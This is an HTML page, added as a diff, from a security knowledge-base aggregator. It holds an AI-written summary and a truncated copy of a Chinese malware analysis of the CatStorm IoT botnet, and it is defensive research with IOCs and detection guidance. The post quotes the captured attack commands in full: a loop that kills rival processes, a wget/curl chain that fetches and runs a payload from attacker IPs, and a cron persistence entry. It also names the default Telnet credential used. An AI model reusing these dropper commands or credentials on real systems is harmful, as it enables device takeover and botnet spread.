@@ -1,0 +1,313 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>CatStorm 僵尸网络的投递链、自删除与反调试 - 安全知识库</title>
+    <style>
+        :root {
+            --primary: #2196f3;
+            --primary-dark: #1976d2;
+            --accent: #00bcd4;
+            --bg: #f5f7fa;
+            --card-bg: #ffffff;
+            --text: #333;
+            --text-light: #666;
+            --border: #e0e0e0;
+            --tag-bg: #e3f2fd;
+            --tag-text: #1565c0;
+            --danger: #f44336;
+        }
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, "Helvetica Neue", Arial, "PingFang SC", "Microsoft YaHei", sans-serif;
+            background: var(--bg);
+            color: var(--text);
+            line-height: 1.6;
+        }
+        /* 顶部横幅 */
+        .hero {
+            background: linear-gradient(135deg, var(--primary), var(--accent));
+            color: #fff;
+            padding: 60px 20px 40px;
+            text-align: center;
+            box-shadow: 0 4px 20px rgba(0,0,0,.15);
+        }
+        .hero h1 { font-size: 2.4em; margin-bottom: 10px; }
+        .hero p { font-size: 1.1em; opacity: .9; }
+        .hero .stats { margin-top: 20px; display: flex; justify-content: center; gap: 30px; flex-wrap: wrap; }
+        .hero .stat { text-align: center; }
+        .hero .stat .num { font-size: 2em; font-weight: 700; }
+        .hero .stat .label { font-size: .85em; opacity: .85; }
+        /* 导航/筛选 */
+        .toolbar {
+            background: var(--card-bg);
+            padding: 15px 20px;
+            border-bottom: 1px solid var(--border);
+            position: sticky; top: 0; z-index: 100;
+            box-shadow: 0 2px 8px rgba(0,0,0,.06);
+        }
+        .toolbar-inner {
+            max-width: 1200px; margin: 0 auto;
+            display: flex; gap: 12px; align-items: center; flex-wrap: wrap;
+        }
+        .toolbar input[type="text"] {
+            flex: 1; min-width: 200px;
+            padding: 8px 14px; border: 1px solid var(--border);
+            border-radius: 20px; font-size: .95em; outline: none;
+        }
+        .toolbar input[type="text"]:focus { border-color: var(--primary); }
+        .toolbar select {
+            padding: 8px 12px; border: 1px solid var(--border);
+            border-radius: 20px; background: #fff; cursor: pointer; font-size: .9em;
+        }
+        /* 标签云 */
+        .tag-cloud {
+            max-width: 1200px; margin: 20px auto; padding: 0 20px;
+            display: flex; gap: 10px; flex-wrap: wrap; justify-content: center;
+        }
+        .tag-cloud a {
+            padding: 5px 14px; background: var(--tag-bg); color: var(--tag-text);
+            border-radius: 15px; text-decoration: none; font-size: .85em;
+            transition: .2s;
+        }
+        .tag-cloud a:hover { background: var(--primary); color: #fff; }
+        .tag-cloud a .count { opacity: .6; font-size: .85em; }
+        /* 文章列表 */
+        .container { max-width: 1200px; margin: 0 auto; padding: 20px; }
+        .article-grid {
+            display: grid; grid-template-columns: repeat(auto-fill, minmax(340px, 1fr));
+            gap: 20px;
+        }
+        .card {
+            background: var(--card-bg); border-radius: 12px; overflow: hidden;
+            box-shadow: 0 2px 12px rgba(0,0,0,.08); transition: .25s;
+            display: flex; flex-direction: column;
+        }
+        .card:hover { transform: translateY(-4px); box-shadow: 0 8px 24px rgba(0,0,0,.12); }
+        .card-banner { width: 100%; height: 170px; object-fit: cover; background: linear-gradient(135deg,#eceff1,#cfd8dc); }
+        .card-body { padding: 16px 18px; flex: 1; display: flex; flex-direction: column; }
+        .card-meta { font-size: .8em; color: var(--text-light); margin-bottom: 8px; }
+        .card-meta .site-badge {
+            display: inline-block; padding: 2px 8px; border-radius: 10px;
+            background: var(--tag-bg); color: var(--tag-text); margin-right: 8px; font-weight: 600;
+        }
+        .card-title { font-size: 1.05em; font-weight: 600; margin-bottom: 8px; line-height: 1.4; }
+        .card-title a { color: var(--text); text-decoration: none; }
+        .card-title a:hover { color: var(--primary); }
+        .card-summary { font-size: .88em; color: var(--text-light); flex: 1; }
+        .card-tags { margin-top: 10px; display: flex; gap: 6px; flex-wrap: wrap; }
+        .card-tag {
+            padding: 2px 10px; border-radius: 12px; font-size: .75em;
+            background: var(--tag-bg); color: var(--tag-text);
+        }
+        .card-tag.unmatched { background: #fff3e0; color: #e65100; }
+        .card-footer { margin-top: 12px; display: flex; justify-content: space-between; align-items: center; }
+        .card-footer a.read { color: var(--primary); text-decoration: none; font-size: .85em; font-weight: 600; }
+        .card-footer a.read:hover { text-decoration: underline; }
+        /* 单文章详情 */
+        .detail { max-width: 860px; margin: 0 auto; padding: 30px 20px 60px; }
+        .detail h1 { margin-bottom: 12px; line-height: 1.3; }
+        .detail .meta { color: var(--text-light); margin-bottom: 24px; font-size: .9em; }
+        .detail .analysis {
+            background: var(--card-bg); border-radius: 12px; padding: 24px 28px;
+            box-shadow: 0 2px 12px rgba(0,0,0,.06); white-space: pre-wrap;
+            line-height: 1.8; font-size: .95em;
+        }
+        .detail .section-title { margin: 20px 0 10px; font-size: 1.1em; color: var(--primary-dark); }
+        .back-link { color: var(--primary); text-decoration: none; margin-bottom: 20px; display: inline-block; }
+        .back-link:hover { text-decoration: underline; }
+        .empty { text-align: center; padding: 60px 20px; color: var(--text-light); }
+        footer { text-align: center; padding: 30px; color: var(--text-light); font-size: .85em; }
+        @media (max-width: 600px) {
+            .hero h1 { font-size: 1.6em; }
+            .article-grid { grid-template-columns: 1fr; }
+        }
+    </style>
+</head>
+<body>
+    <div class="hero">
+        <h1>📡 安全知识库</h1>
+        <p>技术博客文章 AI 分析与可视化收集</p>
+    </div>
+<div class="detail">
+    <a class="back-link" href="../index.html">← 返回列表</a>
+    <h1>CatStorm 僵尸网络的投递链、自删除与反调试</h1>
+    <div class="meta">
+        <span class="site-badge" style="display:inline-block;padding:2px 8px;border-radius:10px;background:#e3f2fd;color:#1565c0;font-weight:600;">xz</span>
+        发布日期：2026-12-12
+ · 作者：李寅骁 · <a href="https://xz.aliyun.com/news/93659" target="_blank" rel="noopener" style="color:#2196f3;">查看原文 ↗</a>    </div>
+
+    <div style="margin-bottom:16px;">
+        <strong>原始标签：</strong>
+        <span style="padding:2px 8px;background:#f5f5f5;border-radius:8px;font-size:.8em;margin:2px;">二进制安全</span>
+    </div>
+
+    <div style="margin-bottom:20px;">
+        <strong>AI 匹配标签：</strong>
+        <div class="tag-group" style="margin-top:8px;">
+            <span class="card-tag" style="display:inline-block;padding:4px 12px;border-radius:12px;font-size:.9em;background:#e3f2fd;color:#1565c0;">主机安全</span>：主机威胁检测、无文件攻击、防御规避、恶意进程检测、持久化        </div>
+    </div>
+
+    <h2 class="section-title">📋 AI 分析报告</h2>
+    <div class="analysis">该文章是对CatStorm IoT僵尸网络样本的深度恶意软件分析，核心覆盖持久化机制、防御规避（反调试/自删除/伪装）、无文件效果技术与主机侧检测方法，与标签库主机安全类多个子标签高度匹配。
+
+【攻击事件背景】2026年12月10日，研究人员的联网蜜罐Telnet端口被CatStorm僵尸网络入侵。攻击者未使用任何新漏洞，仅凭一个2019年已在Mirai扫描字典中流通的路由器默认口令root/xc3511（2016年Mirai曾用该口令感染数十万台设备）完成入侵，投递5.6MB的Go二进制。样本自称catstorm/Bot，以Go 1.24.0（2025年2月发布）编译，属新近构建产物，具备门罗币挖矿与15种传输层/应用层洪泛能力，体现IoT僵尸网络【装载器占地盘、二进制负责变现】的主流分工模式。
+
+【时间线】入侵全程仅78秒：00:03:19（UTC）蜜罐Telnet端口收到212.189.119.89连接；2秒后以root/xc3511登录成功；00:03:22执行uname -m探测架构，遍历/dev/shm、/var/run、/run、/tmp、/root寻找可写目录，并将busybox、wget、curl、tftp全部chmod 755；同期遍历/proc，将exe路径匹配/.b*或*systemd-update*的进程kill -9清场（消灭同行竞争者，暴露IoT僵尸网络地盘争夺）；00:03:27三源双工具下载（主源82.38.148.210、备源212.189.119.89，wget/curl互备，全失败echo NODROP上报）；00:03:29样本以.b full后台执行；3秒后改写cron（*/5 * * * *）；最后以INFECTED/NOBOT/IOT_DONE回显收尾，证明背后是自动化批量投放框架而非人工操作。
+
+【攻击原理】(1)初始访问：Telnet默认口令爆破，无漏洞利用；(2)反取证构建：-trimpath=true抹除构建机路径、主动关闭vcs.revision与vcs.time、CGO_ENABLED=0纯静态链接不依赖目标机libc；(3)持久化：六个互相独立的installer函数（installSystemd/installCron/installCronDir/installInitd/installProfile/installRcLocal），实验实证三条——systemd unit伪装为System Update Service并配Restart=always+RestartSec=10实现10秒自愈、cron @reboot加每10分钟拉起、profile.d任意用户登录触发，三条路径覆盖服务管理/定时任务/登录触发三个独立层面；(4)自删除：copyFile复制自身→execve启动副本→unlink删除文件，进程靠inode引用续命，效果与memfd纯内存方案相似（磁盘查不到文件）但原理完全不同，/proc/PID/exe显示(deleted)且普通用户无权读取构成额外隐藏层；(5)反调试：检测到ptrace附加（读/proc/self/status的TracerPid）后进入exec自空转，几十秒内重复exec自身数千次、毫秒级间隔、零文件零网络行为，使strace/ltrace分析者观测到完全虚假的行为并得出与事实相反的结论；(6)环境判定：读取/proc/1/ns/pid检测容器/PID命名空间，判定不通过时降级为纯fork扩散，不落地任何持久化文件。
+
+【攻击详情】静态侧：ELF 64位静态链接，strip移除.symtab/.strtab但Go运行时必需的pclntab保留近乎完整函数清单，可还原源码目录结构（bot.go主控、process驻留自保、Methods挖矿、l4/l7攻击实现）；主控仅main/methodAllowed/resolveDomain/startAttack四个函数，自身不含扫描爆破与横向移动代码。伪装资源池：25个技术品牌文件名池（google/amazon/github等，/tmp/.前缀）、13个SNI伪造池（netflix/twitter/shopify等高频SaaS域名）、DNS服务器池（1.1.1.1/8.8.8.8/9.9.9.9用于洪泛伪造源地址）、搜索引擎URL模板（含l.facebook.com与t.co短链跳转）伪装正常搜索流量、PHPSESSID等会话Cookie名组，按一个请求在链路上留下的所有可识别痕迹逐项准备伪装值。攻击能力：15种洪泛分三类——L4通用协议栈洪水（Ack/Syn/Tcp/Udp/Pps/Ssh/Dnsflood等）、L4定向业务攻击（Minecraft/Fortnite/Discord，对应DDoS黑产按需勒索高频目标）、L7应用层（Httpflood/Httpbypassflood）；Dnsflood自构造合法DNS报文穿透仅做格式校验的防护；Httpflood带十进制/十六进制变形编码；攻击前先resolveDomain解析域名再打IP以绕过依赖域名识别的CDN防护。挖矿为外挂xmrig-x64（stratum+tcp协议、落地名/tmp/.upd），配RunSpeedtest/getRAMMB自评估肉鸡带宽与内存价值以分流DDoS与挖矿任务。进程特征：comm恒等于启动文件basename（.t_&lt;pid&gt;或systemd-update），每进程稳定9线程、CPU约1.8%。
+
+【攻击特征与检测】IOC：SHA256 6ade1440b27e51633a4b90c7e814adfd58f6f6175f092a4b2979ddcb75dcd3b4、投递IP 82.38.148.210与212.189.119.89、口令root/xc3511、落地名.b与/usr/lib/systemd/systemd-update。主机侧自查：find查找隐藏可执行文件（刻意避开busybox与coreutils的ls格式差异）、cron任务排查、持久化五件套检查、/etc/ld.so.preload非空即高危、遍历/proc检查exe含(deleted)的进程（磁盘取证失效时的关键检测手段）、CPU异常排序；配套YARA规则ELF_CatStorm_Bot。方法论警示：仅靠strace得出的结论在该样本上可能与事实完全相反；静态结论需动态对账——本文推翻memfd_create假设、将40个品牌词修正为25个文件名池、实证三条持久化路径并保留ld.so.preload写入与xmrig拉取为静态结论；降级态实例仅表现为同名进程堆，按固定特征排查会漏检。最深刻观察：十年前Mirai用过的口令至今依然有效，攻击面演进速度与攻击工具演进速度严重不匹配。</div>
+    <p style="margin-top:10px;color:#999;font-size:.8em;">分析时间：2026-12-19T18:21:06</p>
+
+    <h2 class="section-title">📄 文章正文</h2>
+    <div class="analysis" style="white-space:pre-wrap;">摘要
+2026 年 12 月 10 日，笔者的一台联网蜜罐的 Telnet 端口从被连上到脚本跑完收尾，全程只用了 78 秒。入侵者没有使用任何新漏洞，靠的是一个 2019 年就已在 Mirai 扫描字典里流通的路由器默认口令，投下一个 5.6 MB 的 Go 二进制。该样本自称 catstorm/Bot，编译于 Go 1.24.0，具备门罗币挖矿与十五种传输层、应用层洪泛能力，代码里并列六条互相独立的持久化路径（本次实验只触发其中三条）。在隔离环境中复现后，两条静态推测得到证实，一条被推翻——自我删除的机制与最初判断正好相反。样本还带有一处针对动态分析工具的反调试逻辑：被 ptrace 附加后，它进入自 exec 空转，几十秒内重复 exec 自身上千次、间隔在毫秒级，期间不产生任何文件与网络行为。这意味着仅靠 strace 得出的分析结论，在这个样本上有可能与事实相反。这一点比样本本身更值得写下来：以往针对 Go 恶意软件的反调试讨论，多集中在代码混淆与字符加密，落点在&#34;怎么读懂它&#34;；而这个样本把力气花在了&#34;怎么让你读错&#34;——它不阻止你观测，只是让你在错误的观测位置上得到一份自洽的假结论。本文的落点就在这里：还原完整投递链，逐条核对静态与动态的结论差异，并给出绕开该反调试的观测方法与检测规则。
+关键词
+僵尸网络；IoT 安全；Go 恶意软件；反调试；自删除可执行文件；YARA
+一、78 秒的投递
+2026 年 12 月 10 日 00:03:19（UTC），蜜罐的 Telnet 端口收到来自
+212.189.119.89
+的连接。两秒后，对方以
+root / xc3511
+登录成功。
+此后的动作没有停顿。00:03:22 执行
+uname -m
+探架构；两秒内依次尝试
+/dev/shm
+、
+/var/run
+、
+/run
+、
+/tmp
+、
+/root
+找可写目录，同时把机器上能找到的下载工具——busybox、wget、curl、tftp——全部
+chmod 755
+，确保后续无论哪个能用都能跑起来。
+00:03:25 出现了这次捕获里最有意思的一行：
+for p in /proc/[0-9]*; do
+  X=$(readlink $p/exe 2&gt;/dev/null)
+  case &#34;$X&#34; in */.b*|*systemd-update*) kill -9 ${p##*/} ;; esac
+done
+它遍历
+/proc
+，把所有可执行文件路径形如
+.b
+或
+systemd-update
+的进程直接
+kill -9
+。
+在落地之前，它先清场
+，把上一个占着这台机器的同行赶走。IoT 僵尸网络之间的地盘争夺，在这个细节上暴露得非常直白。
+清场之后才投递。00:03:27：
+wget -O .b http://82.38.148.210/x86_64 ||
+curl -s -o .b http://82.38.148.210/x86_64 ||
+wget -O .b http://212.189.119.89/x86_64 || echo NODROP
+主源
+82.38.148.210
+，备源是它自己的连接地址
+212.189.119.89
+，wget 不通就换 curl，全失败才
+echo NODROP
+上报。三源、双工具、带失败回报，这套写法只能来自反复迭代过的投放框架。
+00:03:29
+.b full &gt;/dev/null 2&gt;&amp;1 &amp;
+，样本转入后台。三秒后 cron 被改写：
+*/5 * * * * /dev/shm/.b full &gt;/dev/null 2&gt;&amp;1
+随后一行自我确认：
+ls /tmp/.bot.full.lock &amp;&amp; echo INFECTED || echo NOBOT
+，最后以
+echo IOT_DONE
+收尾。
+INFECTED
+、
+NOBOT
+、
+IOT_DONE
+三个回显字符串说明背后不是人在操作，是一套自动化框架在批量投放，靠回显逐台判定结果。
+从连上到断开，78 秒。
+二、静态：它看起来能做什么
+样本 5,914,808 字节，ELF 64 位，静态链接，入口点
+0x4785e0
+，16 个节区。
+SHA256   6ade1440b27e51633a4b90c7e814adfd58f6f6175f092a4b2979ddcb75dcd3b4
+BuildID  f6854be3f402658a4933a2eb684f4c754030eedb
+go version -m
+能直接读出构建信息：
+path    catstorm/Bot
+mod     catstorm        (devel)
+go1.24.0
+-buildmode=exe  -compiler=gc  -trimpath=true
+CGO_ENABLED=0  GOARCH=amd64  GOOS=linux  GOAMD64=v1
+三个细节。
+Go 1.24.0 发布于 2025 年 2 月，样本必然构建于此之后。它在 12 月初就出现在野外，是一份很新的编译产物，不是流传多年的老样本。
+-trimpath=true
+抹掉了构建机的绝对路径，
+.go.buildinfo
+里也没有
+vcs.revision
+和
+vcs.time
+。Go 默认会把 Git 提交与构建时间写进二进制，这里两项全空，是主动关闭而非默认结果。属于有针对性的反取证。
+CGO_ENABLED=0
+意味着纯静态链接，不依赖目标机的 libc 版本。拿到就能跑。
+2.1 符号表被剥了，但函数名还在
+readelf -S
+的节区表里根本找不到
+.symtab
+和
+.strtab
+——
+strip
+之后这两个节被整个移除，只留下一个长度为 0 的
+.gosymtab
+。但函数名依然完整可见。
+原因是 Go 运行时需要一张程序计数器到函数的映射表（
+pclntab
+/
+gopclntab
+）来支撑 panic 栈展开与运行时调度。这张表剥不掉，剥了程序就跑不起来。所以对 Go 恶意软件而言，
+strip
+基本不构成防护，分析者仍能拿到近乎完整的函数清单。
+2.2 从函数名还原源码结构
+从
+pclntab
+提取的函数名可以还原作者的目录组织：
+catstorm/Bot/bot.go
+catstorm/Bot/process/linux.go
+catstorm/Bot/Methods/rng.go
+catstorm/Bot/Methods/monero.go
+主控逻辑集中在
+main
+包，只有四个核心函数：
+main.main
+（主循环）、
+main.methodAllowed
+（指令校验）、
+main.resolveDomain
+（目标解析）、
+main.startAttack
+（攻击调度）。收指令、校验、解目标、起协程，结构极简。
+这是一个纯粹的
+执行端
+。它自己不含扫描、爆破、横向移动的代码，扩散由上层的 Shell 脚本完成。装载器负责占地盘，二进制负责变现——这是近几年 IoT 僵尸网络的主流分工。
+process
+包负责驻留与自保，
+Methods
+包负责挖矿与辅助功能，
+l4
+/
+l7
+分别是传输
+...(正文已截断，完整内容请查看原文)</div>
+</div>
+    <footer>
+        由知识收集程序自动生成 · 数据来源：xz    </footer>
+</body>
+</html>
